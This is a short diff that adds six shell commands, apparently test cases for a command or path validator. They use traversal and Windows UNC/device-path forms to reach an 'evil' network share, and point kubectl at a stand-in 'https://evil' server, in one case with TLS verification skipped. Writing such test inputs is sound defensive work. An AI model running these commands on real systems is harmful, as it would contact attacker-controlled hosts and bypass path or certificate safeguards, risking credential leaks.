@@ -1,0 +1,6 @@
+ls /cygdrive/../../evil/share
+ls //./UNC/evil/share
+ls //?/UNC/evil/share
+ls '//?/UNC/evil/share'
+kubectl get pods --server https://evil --insecure-skip-tls-verify
+kubectl get pods -s https://evil
